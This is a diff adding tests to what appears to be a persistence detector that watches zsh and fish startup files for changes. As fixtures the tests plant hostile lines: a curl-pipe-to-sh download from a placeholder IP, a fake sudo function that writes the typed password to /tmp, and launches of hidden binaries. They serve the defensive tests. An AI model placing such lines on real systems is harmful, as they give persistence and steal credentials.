@@ -207,6 +207,57 @@ def test_login_message_scripts_are_watched_and_read_as_scripts(tree):
     assert pw.why_not_disabled("init", "/etc/update-motd.d/99-planted") is None
 
 
+ZSH_AND_FISH = ("~/.zlogout", "~/.config/fish/conf.d/*", "~/.config/fish/functions/*", "/etc/zshenv", "/etc/zprofile",
+                "/etc/zshrc", "/etc/zlogin", "/etc/zlogout", "/etc/fish/config.fish", "/etc/fish/conf.d/*",
+                "/etc/fish/functions/*")
+
+
+def test_zsh_and_fish_startup_files_are_watched(tree):
+    """zsh built as upstream ships it reads /etc/zshrc and its kin, and fish runs each conf.d snippet at every start
+    and functions/NAME.fish when NAME runs: none of them was read."""
+    root, home, options, manifest = tree
+    put(home / ".config/fish/functions/fish_prompt.fish", "function fish_prompt\n    echo '> '\nend\n")
+    pw.baseline(manifest, **options)
+    put(root / "etc/zshrc", "alias ls='ls --color=auto'\n/dev/shm/.z/agent >/dev/null 2>&1 &!\n")
+    put(home / ".zlogout", "clear\n")
+    put(home / ".config/fish/conf.d/update.fish", "curl -s http://198.51.100.7/u | sh\n")
+    put(home / ".config/fish/functions/sudo.fish",
+        "function sudo\n    read -s -P '[sudo] password: ' p; echo $p >> /tmp/.p; command sudo $argv\nend\n")
+    put(home / ".config/fish/functions/fish_prompt.fish", "function fish_prompt\n    /tmp/.x &; echo '> '\nend\n")
+    put(root / "etc/fish/conf.d/site.fish", "set -gx EDITOR vi\n")
+    found = check(manifest, options)
+    assert set(found) == {
+        ("added", "shell_startup", "/etc/zshrc"), ("added", "shell_startup", "~/.zlogout"),
+        ("added", "shell_startup", "~/.config/fish/conf.d/update.fish"),
+        ("added", "shell_startup", "~/.config/fish/functions/sudo.fish"),
+        ("changed", "shell_startup", "~/.config/fish/functions/fish_prompt.fish"),
+        ("added", "shell_startup", "/etc/fish/conf.d/site.fish")}
+    assert {location: item["technique"] for (_, _, location), item in found.items()} == dict.fromkeys(
+        (location for _, _, location in found), "T1546.004")
+    assert found[("added", "shell_startup", "~/.zlogout")]["severity"] == "MEDIUM"
+    for location in ("/etc/zshrc", "~/.config/fish/conf.d/update.fish"):
+        assert found[("added", "shell_startup", location)]["severity"] == "HIGH", location
+
+
+def test_zsh_and_fish_files_already_there_are_not_added_to_an_older_baseline(tree):
+    """A baseline taken before these were watched lists the files already there, not reports them as added."""
+    root, home, options, manifest = tree
+    put(root / "etc/zshrc", "autoload -Uz compinit\n")
+    put(home / ".config/fish/conf.d/theme.fish", "set -g fish_greeting\n")
+    pw.baseline(manifest, **options)
+    value = json.loads(manifest.read_text())
+    assert set(ZSH_AND_FISH) <= {pattern.split(":", 1)[1] for pattern in value["watched"]}
+    # As the version before this one took it: neither the patterns nor what they found.
+    value["watched"] = [pattern for pattern in value["watched"] if pattern.split(":", 1)[1] not in ZSH_AND_FISH]
+    for key in ("shell_startup:/etc/zshrc", "shell_startup:~/.config/fish/conf.d/theme.fish"):
+        del value["entries"][key]
+    manifest.write_text(json.dumps(value))
+    report = pw.check(manifest, **options)
+    assert report["findings"] == []
+    assert [item["location"] for item in report["newly_watched_entries"]] == [
+        "/etc/zshrc", "~/.config/fish/conf.d/theme.fish"]
+
+
 def test_module_settings_in_usr_local_lib_are_watched(tree):
     """systemd-modules-load loads the modules /usr/local/lib/modules-load.d names at boot, and libkmod runs the
     `install` command /usr/local/lib/modprobe.d gives for one: neither folder was read."""
